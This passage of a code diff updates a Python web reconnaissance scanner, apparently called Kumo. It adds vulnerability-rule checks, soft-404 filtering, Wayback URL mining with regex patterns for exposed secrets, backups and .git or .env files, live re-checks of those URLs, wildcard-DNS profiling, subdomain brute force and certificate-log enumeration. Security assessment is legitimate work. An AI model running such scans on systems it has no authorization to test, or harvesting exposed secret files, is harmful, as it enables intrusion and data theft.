+            if not ((path == "/") or port or all(g.get("root_ok") for g in group)):
+                if base_sigs and _is_catchall(r, base_sigs, path):
+                    return
+                if _looks_soft_404(r):
+                    return
             # The site's own routing/search page answering for this path is not
             # product evidence (e.g. GitHub serves "phpMyAdmin · GitHub" for
-            # /phpmyadmin/). We test for the *site brand* rather than a bare path
-            # echo, because for real products the path and the product name are
-            # legitimately the same (phpinfo.php → "phpinfo()").
-            #
-            # Not for the root path. The brand is derived FROM the homepage, so
-            # testing the homepage against it always matched: every rule with
-            # path "/" was suppressed before its matchers ran, on every real
-            # site. That silently killed jenkins-panel and the router
-            # default-login rule, and would kill any rule that reads the
-            # homepage (a server-header version check, for instance). The
-            # homepage legitimately IS the site's own page; there is nothing to
-            # suppress.
-            if rule["path"].split("?")[0].strip("/") and _is_site_own_page(r, brand):
-                return
-            # Scrub the requested path so product matchers can't match the URL
-            # echoed back. Only whole-path forms and long segments are removed —
-            # scrubbing short tokens (e.g. "php" from /phpinfo.php) would also
-            # destroy legitimate body text such as "PHP Version".
-            scrub = _rule_scrub(rule, domain)
-            if _eval_rule(r, rule, scrub):
-                with _lk:
-                    findings.append({
-                        "name": rule["name"],
-                        "severity": rule["severity"],
-                        "path": rule["path"],
-                        "url": url,
-                        "status": r.status_code,
-                        "size": len(r.content),
-                        "description": rule.get("description", ""),
-                        "rule_id": rule["id"],
-                        "source": "rule_playbook",
-                        # "confirmed" means the response itself carried the
-                        # evidence. A version rule only compared a number the
-                        # server advertised, which a backported distro patch can
-                        # leave stale, so it says so rather than implying proof.
-                        "confidence": rule.get("confidence", "confirmed"),
-                    })
+            # /phpmyadmin/). Not for the root path: the brand is derived FROM
+            # the homepage, so every "/" rule would be suppressed.
+            own = (not root) and _is_site_own_page(r, brand)
+            out = []
+            for rule in group:
+                if own and not rule.get("own_page_ok"):
+                    continue
+                scrub = scrub_for(rule)
+                if rule.get("on_blocked") and severities is None and r.status_code in (401, 403):
+                    out.append(blocked(rule, r, url, path, method, port, base_url, scrub))
+                    continue
+                if rule.get("on_5xx") and r.status_code == 500:
+                    out.append(make(rule, r, url, path, method, port, name=rule["name"] + " (server error)",
+                                    severity="low", description="HTTP 500 — server error triggered"))
+                    continue
+                if rule.get("usable") and not usable(r):
+                    continue
+                if not _eval_rule(r, rule, scrub):
+                    continue
+                # some flaws only exist when a feature is on (HTTP/2 for
+                # NGINX2Root): check it before reporting
+                if rule.get("requires_h2") and not _supports_alpn(domain, port or 443, "h2"):
+                    continue
+                v = None
+                ex = rule.get("extract")
+                if ex:
+                    m = _re.search(ex["regex"], _resp_part(r, ex.get("part", "body")) or "")
+                    v = m.group(1) if m else ex.get("default")
+                    if v is None:
+                        continue
+                out.append(make(rule, r, url, path, method, port, v=v))
+            with _lk:
+                findings.extend(out)
             return
 
-    all_rules = VULN_RULES + [r for r in VULN_RULES_EXTENDED
-                              if r["path"] not in {x["path"] for x in VULN_RULES}]
     with concurrent.futures.ThreadPoolExecutor(max_workers=25) as ex:
-        list(ex.map(run, all_rules))
-    return findings
+        list(ex.map(run, groups.items()))
+
+    # path fallbacks of one check report once: the first rule in list order wins
+    best = {}
+    for f in findings:
+        g = f.get("_group")
+        if g and (g not in best or f["_order"] < best[g]["_order"]):
+            best[g] = f
+    out = [f for f in findings if not f.get("_group") or best.get(f["_group"]) is f]
+    for f in out:
+        f.pop("_group", None)
+        f.pop("_order", None)
+    return out
 
 
 def _rule_scrub(rule, domain=None):
@@ -5218,6 +6992,16 @@ def scan_robots(domain):
 
 def _catchall_baseline(domain, prefix="/", n=3, timeout=6):
     """
+    Shared per scan: the vuln scanner's four layers, the CMS module and the
+    panels module each built their own baseline (five sets of random-path
+    probes per scan). One per (host, prefix) is enough.
+    """
+    return _once(("baseline", (domain or "").lower(), prefix),
+                 lambda: _catchall_baseline_raw(domain, prefix, n, timeout))
+
+
+def _catchall_baseline_raw(domain, prefix="/", n=3, timeout=6):
+    """
     Probe random non-existent paths and record how the host answers them.
 
     Returns a dict with the observed statuses and raw body sizes. Sizes are kept
@@ -5329,19 +7113,28 @@ def _is_catchall(r, base, path=None):
         if r.status_code not in base["statuses"]:
             return False
         size = len(r.content)
-        for bs in base["sizes"]:
-            # allow the larger of 256 bytes or 15% — covers echoed paths,
-            # timestamps, request-ids and CSRF tokens in error pages
-            if abs(size - bs) <= max(256, bs * 0.15):
-                return True
-        # fall back to comparing the body text itself
         try:
             txt = (r.text or "")[:600]
-            for sample in base.get("samples", []):
-                if txt and sample and _similar(txt, sample) > 0.85:
-                    return True
         except Exception:
-            pass
+            txt = ""
+        samples = list(base.get("samples") or [])
+        for n, bs in enumerate(base["sizes"]):
+            # Within the larger of 256 bytes or 15%, an answer may be the same
+            # page with an echoed path, a timestamp or a CSRF token in it. On a
+            # small catch-all page that window swallowed every small file: a
+            # site answering unknown paths with a 19-byte page hid its 222-byte
+            # .env, its .git/config and its backup.sql. So outside a tight
+            # margin the text has to look like the catch-all page as well.
+            if abs(size - bs) <= max(256, bs * 0.15):
+                if abs(size - bs) <= max(16, bs * 0.05):
+                    return True
+                sample = samples[n] if n < len(samples) else ""
+                if txt and sample and _similar(txt, sample[:600]) > 0.6:
+                    return True
+        # fall back to comparing the body text itself
+        for sample in samples:
+            if txt and sample and _similar(txt, sample[:600]) > 0.85:
+                return True
     except Exception:
         pass
     return False
@@ -5938,7 +7731,12 @@ def _screenshot_playwright(domain):
     from playwright.sync_api import sync_playwright
     with sync_playwright() as p:
         browser = p.chromium.launch(headless=True, args=["--no-sandbox", "--disable-setuid-sandbox"])
-        page = browser.new_page(viewport={"width": 1280, "height": 800})
+        page_opts = {"viewport": {"width": 1280, "height": 800}}
+        if http_profile(domain):
+            page_opts["user_agent"] = profile_user_agent(domain)
+            if profile_headers(domain):
+                page_opts["extra_http_headers"] = profile_headers(domain)
+        page = browser.new_page(**page_opts)
         page.goto(f"https://{domain}", wait_until="domcontentloaded", timeout=15000)
         page.wait_for_timeout(2000)
         png_bytes = page.screenshot(full_page=False)
@@ -5957,8 +7755,29 @@ def _screenshot_playwright(domain):
 # MODULE: WAYBACK
 # ═══════════════════════════════════════════════════════════════
 
+_WAYBACK_CATS = [
+    # (category, severity if still live, regex on the URL path+query)
+    ("secrets & config", "critical", r'\.(env|ini|conf|config|cfg|ya?ml|properties|pem|key|p12|pfx|ovpn|kdbx)(\?|$)|/\.env|/\.git/|wp-config|credentials'),
+    ("backups & dumps", "critical", r'\.(sql|sql\.gz|bak|backup|old|orig|save|swp|tar|tar\.gz|tgz|zip|rar|7z|gz|dump)(\?|$)'),
+    ("logs & debug", "high", r'\.(log|trace)(\?|$)|/debug|phpinfo|/server-status|/_profiler|/actuator'),
+    ("admin & internal", "medium", r'/(admin|administrator|wp-admin|phpmyadmin|cpanel|manager|console|dashboard|internal|private|staff)(/|$|\?)'),
+    ("API & specs", "medium", r'/(api|graphql|v\d)(/|$)|swagger|openapi|\.wsdl|/rest/'),
+    ("documents", "low", r'\.(pdf|docx?|xlsx?|csv|pptx?)(\?|$)'),
+    ("with parameters", "info", r'\?[^#]*='),
+]
+
+
 def scan_wayback(domain):
-    results = {"snapshot": None, "urls": [], "interesting": []}
+    """
+    Archived URLs, grouped by how interesting they are, and re-checked live.
+
+    The old version took 150 archived URLs and listed 20 that contained a
+    keyword. This pulls up to 5000 unique URLs, sorts them into risk groups,
+    and asks whether the riskiest ones still answer today: an archived
+    backup.zip that still returns 200 is a finding, not history.
+    """
+    results = {"snapshot": None, "urls": [], "interesting": [], "categories": {},
+               "live": [], "findings": []}
 
     r = req(f"https://archive.org/wayback/available?url={domain}", timeout=15)
     if r:
@@ -5969,30 +7788,241 @@ def scan_wayback(domain):
         except Exception:
             pass
 
-    r = req(f"https://web.archive.org/cdx/search/cdx?url=*.{domain}&output=json&fl=timestamp,original,statuscode&collapse=urlkey&limit=150", timeout=20)
+    limit = _env_int("KUMO_WAYBACK_LIMIT", 5000, 0)
+    r = req(f"https://web.archive.org/cdx/search/cdx?url=*.{domain}&output=json"
+            f"&fl=timestamp,original,statuscode,mimetype&collapse=urlkey&limit={limit}", timeout=45)
+    rows = []
     if r:
         try:
             data = r.json()
-            if len(data) > 1:
-                rows = data[1:]
-                urls = set(row[1] for row in rows)
-                timestamps = sorted([row[0] for row in rows])
-                results["urls"] = list(urls)[:100]
-                results["range"] = f"{timestamps[0][:4]} - {timestamps[-1][:4]}" if timestamps else ""
-                results["total"] = len(urls)
-
-                interesting_kw = ["admin", "login", "api", "config", "backup", ".env", ".git",
-                                  "wp-admin", "phpmyadmin", "debug", "test", "staging", ".sql",
-                                  ".bak", "password", "secret", "token", ".log"]
-                results["interesting"] = [u for u in urls if any(k in u.lower() for k in interesting_kw)][:20]
+            rows = data[1:] if len(data) > 1 else []
         except Exception:
-            pass
+            rows = []
+    if rows:
+        urls = sorted(set(row[1] for row in rows))
+        timestamps = sorted(row[0] for row in rows)
+        last_seen = {}
+        for row in rows:
+            last_seen[row[1]] = max(last_seen.get(row[1], ""), row[0])
+        results["urls"] = urls[:300]
+        results["range"] = f"{timestamps[0][:4]} - {timestamps[-1][:4]}" if timestamps else ""
+        results["total"] = len(urls)
+
+        cats = {name: [] for name, _s, _p in _WAYBACK_CATS}
+        sev_of = {}
+        for u in urls:
+            low = u.lower()
+            # static assets are never interesting on their own
+            if re.search(r'\.(png|jpe?g|gif|svg|ico|css|woff2?|ttf|eot|webp|mp4)(\?|$)', low):
+                continue
+            for name, sev, pat in _WAYBACK_CATS:
+                if re.search(pat, low):
+                    cats[name].append(u)
+                    sev_of[u] = sev
+                    break
+        results["categories"] = {k: v[:60] for k, v in cats.items() if v}
+        results["category_counts"] = {k: len(v) for k, v in cats.items() if v}
+        results["interesting"] = [u for name, _s, _p in _WAYBACK_CATS[:5] for u in cats[name]][:40]
+
+        # re-check the riskiest archived URLs against the live site
+        risky = [u for name, _s, _p in _WAYBACK_CATS[:3] for u in cats[name]]
+        risky = risky[:_env_int("KUMO_WAYBACK_RECHECK", 40, 0)]
+        base_cache = {}
+
+        def live(u):
+            try:
+                host = (urlsplit(u).hostname or "").lower()
+                dom = domain.split(":")[0].lower()
+                if not (host == dom or host.endswith("." + dom)):
+                    return None
+                netloc = urlsplit(u).netloc
+                if netloc not in base_cache:
+                    base_cache[netloc] = _catchall_baseline(netloc)
+                rr = requests.get(u, timeout=7, verify=False, allow_redirects=False,
+                                  headers={"User-Agent": DEFAULT_UA})
+            except Exception:
+                return None
+            if rr.status_code != 200 or not rr.content:
+                return None
+            path = urlsplit(u).path or "/"
+            if _is_catchall(rr, base_cache.get(netloc), path) or _looks_soft_404(rr):
+                return None
+            if _looks_like_html(rr.content) and re.search(r'\.(sql|bak|zip|tar|gz|env|log|conf|ya?ml|ini|key|pem)(\?|$)', u.lower()):
+                return None     # an HTML page where a file should be is the app's error page
+            return {"url": u, "status": rr.status_code, "size": len(rr.content),
+                    "archived": last_seen.get(u, "")[:8], "severity": sev_of.get(u, "medium")}
+        if risky:
+            with concurrent.futures.ThreadPoolExecutor(max_workers=10) as ex:
+                results["live"] = [x for x in ex.map(live, risky) if x]
+        for x in results["live"]:
+            results["findings"].append({
+                "name": f"Archived sensitive URL still live: {urlsplit(x['url']).path[:80]}",
+                "severity": x["severity"], "url": x["url"], "status": x["status"], "size": x["size"],
+                "detail": f"Seen in the Wayback Machine ({x['archived'] or 'date unknown'}) and still "
+                          f"answers 200 with {x['size']} bytes today.",
+                "confidence": "confirmed",
+            })
     return results
 
 
 # ═══════════════════════════════════════════════════════════════
 # MODULE: SUBDOMAIN BRUTE FORCE
 # ═══════════════════════════════════════════════════════════════
+
+# ═══════════════════════════════════════════════════════════════
+# SHARED: per-scan memo, DNS chains, wildcard profile, HTTP probe
+# ═══════════════════════════════════════════════════════════════
+
+_ONCE = {}
+_ONCE_LOCK = threading.Lock()
+_ONCE_TTL = 900
+
+
+def _once(key, fn):
+    """
+    Run fn() once per key for _ONCE_TTL seconds; concurrent callers wait.
+
+    Modules run in parallel, and several of them (subdomains, takeover, the
+    surface sweep) need the same subdomain inventory. Without this each one
+    re-queried every passive source; with it the second caller waits for the
+    first and gets the same object.
+    """
+    import time as _t
+    with _ONCE_LOCK:
+        ent = _ONCE.get(key)
+        fresh = bool(ent) and (not ent["ev"].is_set() or _t.time() - ent["t"] < _ONCE_TTL)
+        owner = not fresh
+        if owner:
+            ent = {"ev": threading.Event(), "val": None, "t": _t.time()}
+            _ONCE[key] = ent
+    if owner:
+        try:
+            ent["val"] = fn()
+        finally:
+            ent["t"] = _t.time()
+            ent["ev"].set()
+        return ent["val"]
+    ent["ev"].wait(timeout=600)
+    return ent["val"]
+
+
+def _registrable(host):
+    """Organisational (registrable) domain of a hostname: a.b.example.co.uk -> example.co.uk."""
+    host = (host or "").strip(".").lower()
+    parents = _parent_domains(host)
+    if parents:
+        return parents[-1]
+    return host
+
+
+def _dns_chain(name):
+    """
+    Resolve a name, keeping the CNAME chain.
+
+    Returns {"status": ok|nxdomain|error, "cnames": [...], "ips": [...]}.
+    Uses DNS over HTTPS so the CNAME chain is visible; falls back to the system
+    resolver for addresses when DoH fails.
+    """
+    out = {"status": "error", "cnames": [], "ips": []}
+    ans, status = dns_query_ex(name, "A")
+    out["status"] = status
+    for a in ans or []:
+        t, d = a.get("type"), (a.get("data") or "").rstrip(".").lower()
+        if t == 5 and d:
+            out["cnames"].append(d)
+        elif t == 1 and d:
+            out["ips"].append(d)
+    if status == "error" and not out["ips"]:
+        try:
+            out["ips"] = sorted({ai[4][0] for ai in socket.getaddrinfo(name, None, socket.AF_INET)})
+            out["status"] = "ok"
+        except Exception:
+            pass
+    return out
+
+
+def _host_ips(name):
+    """All IPv4 addresses for a name via the system resolver (empty on failure)."""
+    try:
+        return sorted({ai[4][0] for ai in socket.getaddrinfo(name, None, socket.AF_INET, socket.SOCK_STREAM)})
+    except Exception:
+        return []
+
+
+def _wildcard_profile(domain, probes=3):
+    """
+    What a random, non-existent subdomain resolves to.
+
+    One random name and one IP is not enough: a wildcard behind a round-robin
+    CDN answers each lookup with a different address, so comparing every hit to
+    a single IP let 82 of 109 brute-force names through as real hosts. This
+    keeps every address and /24 seen across several random names, so a hit
+    landing anywhere in that pool is recognised as the wildcard.
+    """
+    import random as _rnd, string as _s
+    prof = {"wildcard": False, "ips": set(), "nets": set()}
+    for _ in range(probes):
+        name = "".join(_rnd.choices(_s.ascii_lowercase + _s.digits, k=14)) + "." + domain
+        ips = _host_ips(name)
+        if ips:
+            prof["wildcard"] = True
+            for ip in ips:
+                prof["ips"].add(ip)
+                prof["nets"].add(".".join(ip.split(".")[:3]))
+    return prof
+
+
+def _wildcard_hit(ips, prof):
+    """True if every address of a hit belongs to the wildcard pool."""
+    if not prof or not prof.get("wildcard") or not ips:
+        return False
+    return all(ip in prof["ips"] or ".".join(ip.split(".")[:3]) in prof["nets"] for ip in ips)
+
+
+def _http_probe(host, timeout=6):
+    """
+    One request to a host: status, title, server, final URL, platforms, CDN.
+
+    The difference between "resolves" and "serves something": a subdomain list
+    that only knows DNS answers cannot tell a live app from a parked record.
+    """
+    out = {"host": host, "status": None, "title": "", "server": "", "url": "",
+           "scheme": None, "platforms": [], "size": 0}
+    if not HAS_REQUESTS:
+        return out
+    for scheme in ("https", "http"):
+        try:
+            r = requests.get(f"{scheme}://{host}/", timeout=timeout, verify=False,
+                             allow_redirects=True,
+                             headers={"User-Agent": DEFAULT_UA, "Accept": "*/*"})
+        except Exception:
+            continue
+        out.update({"status": r.status_code, "scheme": scheme, "url": r.url,
+                    "server": r.headers.get("Server", "")[:60], "size": len(r.content or b"")})
+        out["title"] = _page_title(r)[:120]
+        try:
+            out["platforms"] = _platform_fingerprint((r.text or "")[:100000], dict(r.headers),
+                                                     {c.name: c.value for c in r.cookies})
+        except Exception:
+            pass
+        break
+    return out
+
+
+def _once_reset(domain):
+    """Forget cached per-domain results, so a new scan starts fresh.
+    Skipped while another scan of the same domain is running: wiping its
+    results would make it fetch everything twice."""
+    d = (domain or "").lower()
+    with _HCACHE_LOCK:
+        live = (_HCACHE.get(d) or {}).get("refs", 0) > 0
+    if live:
+        return
+    with _ONCE_LOCK:
+        for k in [k for k in _ONCE if isinstance(k, tuple) and len(k) > 1
+                  and (k[1] == d or str(k[1]).endswith("." + d))]:
+            _ONCE.pop(k, None)
+
 
 def scan_bruteforce(domain):
     wordlist = [
@@ -6012,24 +8042,19 @@ def scan_bruteforce(domain):
     ]
 
     # ── Wildcard DNS detection ──
-    # If a random subdomain resolves, the domain uses wildcard DNS.
-    # All results would be false positives — mark them accordingly.
-    import random, string
-    wildcard_ip = None
-    try:
-        rand_sub = "".join(random.choices(string.ascii_lowercase, k=12))
-        wc = socket.getaddrinfo(f"{rand_sub}.{domain}", None, socket.AF_INET, socket.SOCK_STREAM)
-        wildcard_ip = wc[0][4][0]
-    except Exception:
-        pass  # No wildcard — good
+    # Several random names, every address they return, and their /24s: a
+    # round-robin wildcard answers each lookup with a different address.
+    wprof = _wildcard_profile(domain)
+    wildcard_ip = sorted(wprof["ips"])[0] if wprof["ips"] else None
 
     def check(prefix):
         fqdn = f"{prefix}.{domain}"
         try:
-            r = socket.getaddrinfo(fqdn, None, socket.AF_INET, socket.SOCK_STREAM)
-            ip = r[0][4][0]
-            # Skip if it resolves to the wildcard IP (false positive)
-            if wildcard_ip and ip == wildcard_ip:
+            ips = _host_ips(fqdn)
+            if not ips:
+                raise LookupError(fqdn)
+            ip = ips[0]
+            if _wildcard_hit(ips, wprof):
                 return {"subdomain": fqdn, "ip": ip, "alive": False, "wildcard": True}
             # Verify it's a real host — do an HTTP probe, skip pure redirects
             try:
@@ -6041,7 +8066,8 @@ def scan_bruteforce(domain):
                 # Reject 301/302 that redirect OUT of the domain (catches wildcard CDN redirects)
                 if probe.status_code in (301, 302, 307, 308):
                     location = probe.headers.get("location", "")
-                    if domain not in location:
+                    _lh = (urlsplit(location).hostname or "").lower() if "://" in location else domain
+                    if not (_lh == domain or _lh.endswith("." + domain)):
                         return {"subdomain": fqdn, "ip": ip, "alive": False, "redirect": location}
             except Exception:
                 pass  # Can't HTTP probe — DNS hit is enough evidence
@@ -6056,8 +8082,9 @@ def scan_bruteforce(domain):
     return {
         "found": found,
         "total_checked": len(wordlist),
-        "wildcard_detected": wildcard_ip is not None,
+        "wildcard_detected": wprof["wildcard"],
         "wildcard_ip": wildcard_ip,
+        "wildcard_ips": sorted(wprof["ips"]),
     }
 
 
@@ -6120,12 +8147,376 @@ def _shodan_internetdb_hostnames(domain, max_ips=5, timeout=10):
 
 def scan_subdomains(domain):
     """
-    Aggregate subdomains from 5 free passive sources (no API keys):
+    Passive subdomain inventory, computed once per scan and shared with the
+    takeover module and the live-surface sweep.
+    """
+    return _once(("subdomains", domain.lower()), lambda: _scan_subdomains_raw(domain))
+
+
+# ── Subdomains of subdomains ─────────────────────────────────────────
+# Passive sources list deep names (api.dev.example.com) only when a certificate
+# or a DNS log happened to see them. Teams that run a whole environment under
+# one label (dev., staging., eu., corp.) usually have many more. Kumo picks the
+# busiest of those "zones" and looks inside each one:
+#   - certificate logs for that zone alone (%.dev.example.com): crt.sh often
+#     times out on a large apex, but answers for one zone
+#   - a short wordlist under the zone, with the zone's own wildcard check
+#   - zones found this way can be opened in turn (KUMO_DEEP_LEVELS, default 2)
+# A wildcard certificate (*.dev.example.com) is the strongest hint: someone
+# bought a certificate because names live there.
+_DEEP_WORDS = (
+    "www", "api", "app", "apps", "admin", "portal", "dev", "test", "qa", "uat", "stage", "staging",
+    "prod", "preprod", "beta", "demo", "sandbox", "internal", "intranet", "vpn", "mail", "smtp",
+    "webmail", "auth", "sso", "login", "id", "git", "gitlab", "jenkins", "ci", "build", "grafana",
+    "kibana", "monitor", "status", "metrics", "db", "mysql", "postgres", "redis", "backup", "old",
+    "new", "cdn", "static", "assets", "img", "media", "files", "docs", "wiki", "jira", "confluence",
+    "k8s", "kube", "registry", "docker", "proxy", "gw", "gateway", "m", "web", "secure", "v1", "v2",
+)
+_ZONE_HINTS = {"dev", "development", "staging", "stage", "stg", "test", "qa", "uat", "int", "internal",
+               "corp", "prod", "preprod", "eu", "us", "asia", "api", "cloud", "k8s", "aws", "azure", "gcp",
+               "lab", "labs", "infra", "ops", "admin", "sandbox"}
+
+
+def _crtsh_entries(domain):
+    """crt.sh entries for %.domain, fetched once per scan (None when crt.sh failed)."""
+    def _get():
+        try:
+            r = req(f"https://crt.sh/?q=%.{domain}&output=json", timeout=25)
+            return r.json() if r else None
+        except Exception:
+            return None
+    return _once(("crtsh", domain), _get)
+
+
+def _crtsh_names(entries, suffix):
+    """(names, wildcard zones) under suffix from crt.sh entries."""
+    names, zones = set(), set()
+    for entry in entries or []:
+        for raw in str(entry.get("name_value", "")).split("\n"):
+            n = raw.strip().lower().rstrip(".")
+            if not n:
+                continue
+            if n.startswith("*."):
+                z = n[2:]
+                if z.endswith("." + suffix):
+                    zones.add(z)
+                n = z
+            if n.endswith("." + suffix) and n != suffix:
+                names.add(n)
+    return names, zones
+
+
+# ── More certificate logs than crt.sh ────────────────────────────────
+# crt.sh is the richest index but it is often slow or down on big domains.
+# Three other free CT indexes see the same logs from another angle:
+#   certspotter  SSLMate Cert Spotter API (free without a key for a small
+#                hourly budget; CERTSPOTTER_API_KEY lifts it)
+#   shodan-ctl   Shodan's own CT log mirror (ctl.shodan.io), hostnames list
+#   crt.name     free subdomain index built from CT logs (apex only, 100/day/IP)
+# Pick them with KUMO_CT_SOURCES (comma list, empty or "none" turns them off).
+_CT_SOURCES_DEFAULT = ("certspotter", "shodan-ctl", "crt.name")
+
+
+def _env_int(name, default, lo=None, hi=None):
+    """An int from the environment; a bad or empty value falls back to default."""
+    try:
+        v = int(str(os.environ.get(name, "")).strip())
+    except (TypeError, ValueError):
+        v = default
+    if lo is not None:
+        v = max(lo, v)
+    if hi is not None:
+        v = min(hi, v)
+    return v
+
+
+def _ct_enabled():
+    raw = os.environ.get("KUMO_CT_SOURCES")
+    if raw is None:
+        return list(_CT_SOURCES_DEFAULT)
+    raw = raw.strip().lower()
+    if raw in ("", "none", "off", "0"):
+        return []
+    return [x.strip() for x in raw.split(",") if x.strip() in _CT_SOURCES_DEFAULT]
+
+
+def _ct_collect(raw_names, suffix):
+    """
+    (names, wildcard zones) under suffix from a list of raw DNS names.
+    Some indexes answer with labels only ("api", "api.dev"): when not one
+    item in the answer ends with the suffix, every item is read as a label.
+    """
+    suffix = str(suffix or "").strip().lower().rstrip(".")
+    items = []
+    for raw in raw_names or []:
+        n = str(raw or "").strip().lower().rstrip(".")
+        if n and re.fullmatch(r"(\*\.)?[a-z0-9_\-]+(\.[a-z0-9_\-]+)*", n):
+            items.append(n)
+    labels_only = bool(items) and not any(i == suffix or i.endswith("." + suffix) for i in items)
+    names, zones = set(), set()
+    for n in items:
+        wild = n.startswith("*.")
+        if wild:
+            n = n[2:]
+        if labels_only:
+            n = n + "." + suffix
+        if not n.endswith("." + suffix):
+            continue
+        if wild:
+            zones.add(n)
+        names.add(n)
+    return names, zones
+
+
+def _certspotter_names(domain, pages=None):
+    """Cert Spotter issuances for domain and every name under it. Returns (names, zones, status, complete)."""
+    pages = pages or _env_int("KUMO_CERTSPOTTER_PAGES", 3, 1, 20)
+    key = os.environ.get("CERTSPOTTER_API_KEY", "").strip()
+    headers = {"Accept": "application/json"}
+    if key:
+        headers["Authorization"] = f"Bearer {key}"
+    raw, after, ok, complete = [], None, False, False
+    for _ in range(max(1, pages)):
+        url = (f"https://api.certspotter.com/v1/issuances?domain={domain}"
+               f"&include_subdomains=true&expand=dns_names")
+        if after:
+            url += f"&after={after}"
+        r = req(url, timeout=20, headers=headers)
+        if not r:
+            break
+        try:
+            data = r.json()
+        except Exception:
+            break
+        if not isinstance(data, list):
+            break
+        ok = True
+        if not data:
+            complete = True
+            break
+        for item in data:
+            if isinstance(item, dict):
+                dn = item.get("dns_names")
+                if isinstance(dn, str):
+                    dn = [dn]
+                if isinstance(dn, list):
+                    raw.extend(x for x in dn if isinstance(x, str))
+        nxt = data[-1].get("id") if isinstance(data[-1], dict) else None
+        if not nxt or nxt == after:
+            break                       # cannot page further: the answer may be cut short
+        after = nxt
+    names, zones = _ct_collect(raw, domain)
+    return names, zones, ("ok" if ok else "error"), complete
+
+
+def _shodan_ctl_names(domain):
+    """Hostnames Shodan's CT mirror holds for the domain. Returns (names, zones, status)."""
+    r = req(f"https://ctl.shodan.io/api/v1/domain/{domain}/hostnames", timeout=20,
+            headers={"Accept": "application/json"})
+    if not r:
+        return set(), set(), "error"
+    try:
+        data = r.json()
+    except Exception:
+        return set(), set(), "error"
+    raw = []
+    if isinstance(data, dict):
+        data = next((data[k] for k in ("hostnames", "subdomains", "data", "results", "names")
+                     if isinstance(data.get(k), list)), None)
+    if isinstance(data, list):
+        for item in data:
+            if isinstance(item, str):
+                raw.append(item)
+            elif isinstance(item, dict):
+                raw.append(item.get("hostname") or item.get("name") or item.get("subdomain") or "")
+    else:
+        return set(), set(), "error"
+    names, zones = _ct_collect(raw, domain)
+    return names, zones, "ok"
+
+
+_CT_MESSAGE_WORDS = {"error", "forbidden", "unauthorized", "denied", "ratelimited", "rate_limited",
+                     "invalid", "notfound", "not_found", "busy", "unavailable", "timeout", "null", "none"}
+
+def _crtname_names(domain):
+    """crt.name index for an apex (eTLD+1 only). Plain text, one name per line."""
+    r = req(f"https://crt.name/v1/search?apex={domain}", timeout=20, headers={"Accept": "text/plain"})
+    if not r:
+        return set(), set(), "error"
+    text = r.text or ""
+    if text.lstrip().startswith(("{", "[")):
+        try:
+            data = r.json()
+            items = data if isinstance(data, list) else next(
+                (v for v in data.values() if isinstance(v, list)), None)
+            if items is None:
+                return set(), set(), "error"
+            raw = [i if isinstance(i, str) else (i.get("subdomain") or i.get("name") or i.get("hostname") or "")
+                   for i in items if isinstance(i, (str, dict))]
+        except Exception:
+            return set(), set(), "error"
+    elif "<" in text[:500]:
+        return set(), set(), "error"
+    else:
+        raw = []
+        for line in text.splitlines():
+            parts = line.split()
+            if not parts:
+                continue
+            # "name" or "name first-seen-date"; anything else is a message, not a list
+            if len(parts) > 2 or (len(parts) == 2 and not re.match(r"^\d{4}(\D|$)", parts[1])):
+                return set(), set(), "error"
+            raw.append(parts[0])
+        if len(raw) == 1 and raw[0].strip(".").lower() in _CT_MESSAGE_WORDS:
+            return set(), set(), "error"
+    names, zones = _ct_collect(raw, domain)
+    return names, zones, "ok"
+
+
+def _ct_sources(domain):
+    """
+    The extra CT indexes for one domain, fetched in parallel once per scan:
+    {source: {"names": set, "zones": set, "status": "ok"|"error", "complete": bool}}
+    """
+    def _get():
+        enabled = _ct_enabled()
+        jobs = {
+            "certspotter": lambda: _certspotter_names(domain),
+            "shodan-ctl": lambda: _shodan_ctl_names(domain) + (True,),
+            "crt.name": lambda: _crtname_names(domain) + (True,),
+        }
+        out = {}
+        if not enabled:
+            return out
+        with concurrent.futures.ThreadPoolExecutor(max_workers=len(enabled)) as ex:
+            futs = {k: ex.submit(jobs[k]) for k in enabled}
+            for k, f in futs.items():
+                try:
+                    names, zones, status, complete = f.result()
+                except Exception:
+                    names, zones, status, complete = set(), set(), "error", False
+                out[k] = {"names": names, "zones": zones, "status": status, "complete": complete}
+        return out
+    return _once(("ctsources", domain), _get)
+
+
+def _deep_zones(domain, names, wildcard_zones=(), limit=8, skip=()):
+    """
+    The labels under the apex most worth opening: busy parents of deep names,
+    zones with a wildcard certificate, and environment-like labels.
+    """
+    score = {}
+    reasons = {}
+    for n in names:
+        rel = n[: -len(domain) - 1] if n.endswith("." + domain) else ""
+        parts = rel.split(".")
+        for i in range(1, len(parts)):                  # every parent of a deep name
+            z = ".".join(parts[i:]) + "." + domain
+            score[z] = score.get(z, 0) + 2
+            reasons.setdefault(z, set()).add("has deep names")
+        if len(parts) == 1 and parts[0] in _ZONE_HINTS:
+            z = n
+            score[z] = score.get(z, 0) + 1
+            reasons.setdefault(z, set()).add("environment label")
+    for z in wildcard_zones:
+        if z != domain and z.endswith("." + domain):
+            score[z] = score.get(z, 0) + 6
+            reasons.setdefault(z, set()).add("wildcard certificate")
+    ranked = sorted((z for z in score if z not in skip and not _excluded(z)),
+                    key=lambda z: (-score[z], z.count("."), z))
+    return [{"zone": z, "score": score[z], "reasons": sorted(reasons[z])} for z in ranked[:limit]]
+
+
+def _expand_zone(zone, domain, crt_ok=True, words=_DEEP_WORDS, ct_full=None):
+    """
+    Names under one zone: zone-only certificate logs and a short wordlist.
+    A zone query is only sent to a CT source whose apex answer was missing or
+    cut short (ct_full lists the sources that already gave the whole apex).
+    """
+    found, src = set(), {}
+    ct_full = set(ct_full or ())
+    if not crt_ok:
+        try:
+            r = req(f"https://crt.sh/?q=%.{zone}&output=json", timeout=25)
+            names, _z = _crtsh_names(r.json() if r else [], zone)
+            for n in names:
+                found.add(n)
+                src[n] = "crt.sh (zone)"
+        except Exception:
+            pass
+    if "certspotter" in _ct_enabled() and "certspotter" not in ct_full:
+        try:
+            names, _z, _st, _c = _certspotter_names(zone, pages=1)
+            for n in names:
+                found.add(n)
+                src.setdefault(n, "certspotter (zone)")
+        except Exception:
+            pass
+    if "shodan-ctl" in _ct_enabled() and "shodan-ctl" not in ct_full:
+        try:
+            names, _z, _st = _shodan_ctl_names(zone)
+            for n in names:
+                found.add(n)
+                src.setdefault(n, "shodan-ctl (zone)")
+        except Exception:
+            pass
+    prof = _wildcard_profile(zone)
+    cands = [f"{w}.{zone}" for w in words]
+
+    def _try(name):
+        ips = _host_ips(name)
+        return name if ips and not _wildcard_hit(ips, prof) else None
+
+    with concurrent.futures.ThreadPoolExecutor(max_workers=30) as ex:
+        for n in ex.map(_try, cands):
+            if n:
+                found.add(n)
